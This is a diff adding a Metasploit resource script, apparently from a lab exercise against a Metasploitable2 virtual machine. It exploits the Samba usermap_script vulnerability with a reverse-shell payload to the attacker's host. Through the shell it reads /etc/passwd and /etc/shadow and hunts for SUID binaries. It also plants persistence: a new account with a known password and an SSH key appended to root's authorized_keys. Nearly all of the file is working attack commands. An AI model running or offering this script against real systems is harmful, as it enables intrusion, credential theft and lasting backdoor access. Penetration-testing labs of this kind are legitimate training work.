@@ -1,0 +1,48 @@
+setg ConsoleLogging true
+spool /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/E03_samba.log
+setg LHOST 192.168.153.129
+setg LPORT 4444
+setg ExitOnSession false
+use exploit/multi/samba/usermap_script
+set RHOSTS 192.168.153.136
+set RPORT 445
+set PAYLOAD cmd/unix/reverse
+check
+run -j
+sleep 30
+sessions -l
+sessions -C 'id' -i 1
+sleep 4
+sessions -C 'uname -a' -i 1
+sleep 4
+sessions -C 'hostname' -i 1
+sleep 4
+sessions -C 'cat /etc/issue' -i 1
+sleep 4
+sessions -C 'cat /etc/passwd' -i 1
+sleep 4
+sessions -C 'cat /etc/shadow' -i 1
+sleep 4
+sessions -C 'netstat -antp' -i 1
+sleep 4
+sessions -C 'ps aux' -i 1
+sleep 4
+sessions -C 'find / -perm -4000 -type f 2>/dev/null' -i 1
+sleep 4
+sessions -C 'useradd -m -s /bin/bash forensic_evidence 2>/dev/null' -i 1
+sleep 4
+sessions -C 'echo 'forensic_evidence:Password123!' | chpasswd 2>/dev/null' -i 1
+sleep 4
+sessions -C 'echo 'EXPLOITED_BY_MEMBER1' > /tmp/forensic_marker.txt' -i 1
+sleep 4
+sessions -C 'cat /tmp/forensic_marker.txt' -i 1
+sleep 4
+sessions -C 'mkdir -p /root/.ssh' -i 1
+sleep 4
+sessions -C 'echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC_kali_key' >> /root/.ssh/authorized_keys' -i 1
+sleep 4
+sessions -C 'cat /root/.ssh/authorized_keys' -i 1
+sleep 4
+sessions -l
+spool off
+exit -y
